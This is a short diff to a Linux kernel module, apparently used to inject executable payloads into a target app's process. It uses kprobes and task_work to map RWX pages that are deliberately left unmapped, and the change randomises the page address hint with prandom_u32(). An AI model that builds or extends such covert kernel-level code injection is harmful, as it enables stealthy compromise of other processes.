@@ -26,6 +26,7 @@
 #include <linux/uaccess.h>
 #include <linux/version.h>
 #include <linux/kprobes.h>
+#include <linux/random.h>
 #include <linux/atomic.h>
 #include <linux/sched.h>
 #include <linux/mman.h>
@@ -192,7 +193,7 @@ static const struct file_operations fsd_fops = {
  */
 static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无 */
 static unsigned long fsd_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */
-static atomic_t exec_seq = ATOMIC_INIT(0);static int target_pid;
+static int target_pid;
 static int fired;
 static bool kp_armed;
 static struct kprobe kp;
@@ -234,8 +235,14 @@ static void fsd_work_cb(struct callback_head *head)
 	 * 地址必须每次递变：上一轮的 RWX 页可能还没回收（且 deliberately 不做
 	 * unmap，因为载荷可能仍在飞）。用全局递增序号 + pid 混淆出 hint。
 	 */
+	/*
+	 * 地址每次必须递变：旧的 RWX 页可能还没回收（故意不 unmap）。
+	 * 不能只用模块内的计数器——模块重新加载后它会归零，而目标 App 里的旧页
+	 * 还在（本机实测过：重启模块后 hint 全部撞 EEXIST）。
+	 * 改用 prandom_u32()，并与 current->pid 混淆。
+	 */
 	hint = 0x6000000000UL |
-	       ((unsigned long)(atomic_inc_return(&exec_seq) & 0xffUL) << 20) |
+	       ((unsigned long)(prandom_u32() & 0xfffUL) << 20) |
 	       (0x1000UL * (current->pid & 0xf));
 	hint &= ~(0x1000UL - 1);
 	addr = (void __user *)vm_mmap(NULL, hint, FSD_PAYLOAD_LEN,
